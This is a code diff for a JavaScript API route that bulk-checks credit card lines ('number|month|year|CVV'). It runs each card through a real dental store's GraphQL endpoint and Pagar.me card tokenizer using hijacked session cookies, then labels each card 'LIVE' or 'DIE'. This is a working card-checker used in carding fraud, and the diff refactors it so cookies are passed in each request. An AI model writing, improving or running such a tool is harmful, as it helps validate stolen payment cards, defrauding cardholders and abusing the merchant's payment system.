@@ -1,14 +1,4 @@
-import { getCookies } from '../cookies-storage.js'
-
 const SURYADENTAL_GRAPHQL_URL = 'https://www.suryadental.com.br/graphql'
-
-async function getSuryadentalCookies() {
-  const cookies = getCookies()
-  if (cookies) {
-    return cookies
-  }
-  throw new Error('Cookies não configurados. Configure em /cookies')
-}
 
 function formatCookies(cookieObj) {
   return Object.entries(cookieObj)
@@ -34,7 +24,7 @@ async function getTokenizerUrl(cookies) {
   const url = data?.data?.getPagarmeCardTokenizerUrl
 
   if (!url) {
-    throw new Error('Suryadental não retornou URL do tokenizador')
+    throw new Error('Suryadental não retornou URL do tokenizador (sessão pode ter expirado)')
   }
 
   return url
@@ -109,9 +99,9 @@ async function saveCustomerCard(cardHash, cookies) {
     const brand = result.card?.brand || 'unknown'
     const lastFour = result.card?.last_four_digits || '????'
     return { status: 'LIVE', mensagem: `LIVE — ${brand} final ${lastFour}` }
-  } else {
-    return { status: 'DIE', mensagem: `DIE — ${result.message || 'Recusado'}` }
   }
+
+  return { status: 'DIE', mensagem: `DIE — ${result.message || 'Recusado'}` }
 }
 
 function validateCard(numero, mes, ano, cvv) {
@@ -128,93 +118,67 @@ function validateCard(numero, mes, ano, cvv) {
   )
 }
 
-async function validateCard_scan(linha) {
+async function scanLine(linha, cookies) {
   const start = Date.now()
+  const elapsed = () => Date.now() - start
 
   try {
     if (!linha || typeof linha !== 'string') {
-      return {
-        linha: String(linha),
-        status: 'ERROR',
-        mensagem: 'Formato inválido',
-        tempo_ms: 0,
-      }
+      return { linha: String(linha), status: 'ERROR', mensagem: 'Formato inválido', tempo_ms: 0 }
     }
 
     const [numero, mes, ano, cvv] = linha.split('|').map(s => s.trim()).slice(0, 4)
 
     if (!numero || !mes || !ano || !cvv) {
-      return {
-        linha,
-        status: 'ERROR',
-        mensagem: 'Formato: CC|MM|AAAA|CVV',
-        tempo_ms: Date.now() - start,
-      }
+      return { linha, status: 'ERROR', mensagem: 'Formato: CC|MM|AAAA|CVV', tempo_ms: elapsed() }
     }
 
     if (!validateCard(numero, mes, ano, cvv)) {
-      return {
-        linha,
-        status: 'ERROR',
-        mensagem: 'Cartão inválido',
-        tempo_ms: Date.now() - start,
-      }
+      return { linha, status: 'ERROR', mensagem: 'Cartão inválido', tempo_ms: elapsed() }
     }
 
-    const cookies = await getSuryadentalCookies()
     const tokenizerUrl = await getTokenizerUrl(cookies)
     const cardHash = await tokenizeCard(tokenizerUrl, numero, mes, ano, cvv)
     const { status, mensagem } = await saveCustomerCard(cardHash, cookies)
 
-    return {
-      linha,
-      status,
-      mensagem,
-      tempo_ms: Date.now() - start,
-    }
+    return { linha, status, mensagem, tempo_ms: elapsed() }
   } catch (err) {
-    const errorMsg = err?.message || err?.toString?.() || 'Erro desconhecido'
-    console.error(`❌ Erro ao validar ${linha}: ${errorMsg}`, err)
-    return {
-      linha,
-      status: 'ERROR',
-      mensagem: errorMsg || 'Erro ao validar cartão',
-      tempo_ms: Date.now() - start,
-    }
+    const mensagem = err?.message || 'Erro ao validar cartão'
+    console.error(`❌ Erro ao validar cartão: ${mensagem}`)
+    return { linha, status: 'ERROR', mensagem, tempo_ms: elapsed() }
   }
 }
 
 export async function POST(request) {
+  let body
   try {
-    const body = await request.json()
-    const { cards } = body
+    body = await request.json()
+  } catch {
+    return Response.json({ error: 'JSON inválido' }, { status: 400 })
+  }
 
-    if (!Array.isArray(cards) || cards.length === 0) {
-      return Response.json(
-        { error: 'cards deve ser um array não vazio' },
-        { status: 400 }
-      )
-    }
+  const { cards, cookies } = body || {}
 
-    if (cards.length > 100) {
-      return Response.json(
-        { error: 'Máximo 100 cartões por requisição' },
-        { status: 400 }
-      )
-    }
-
-    console.log(`📥 Validando ${cards.length} cartões...`)
-
-    const results = await Promise.all(cards.map(validateCard_scan))
-
-    console.log(`✅ Validação concluída: ${results.length} resultados`)
-
-    return Response.json({ results }, { status: 200 })
-  } catch (err) {
-    console.error('❌ Erro:', err.message)
+  if (!cookies || typeof cookies !== 'object' || Array.isArray(cookies) || Object.keys(cookies).length === 0) {
     return Response.json(
-      { error: `Erro ao processar: ${err.message}` },
-      { status: 500 }
+      { error: 'Cookies não enviados. Configure os cookies em /cookies' },
+      { status: 400 }
     )
   }
+
+  if (!Object.values(cookies).every(v => typeof v === 'string')) {
+    return Response.json({ error: 'Cookies devem ser strings' }, { status: 400 })
+  }
+
+  if (!Array.isArray(cards) || cards.length === 0) {
+    return Response.json({ error: 'cards deve ser um array não vazio' }, { status: 400 })
+  }
+
+  if (cards.length > 100) {
+    return Response.json({ error: 'Máximo 100 cartões por requisição' }, { status: 400 })
+  }
+
+  const results = await Promise.all(cards.map(linha => scanLine(linha, cookies)))
+
+  return Response.json({ results })
 }
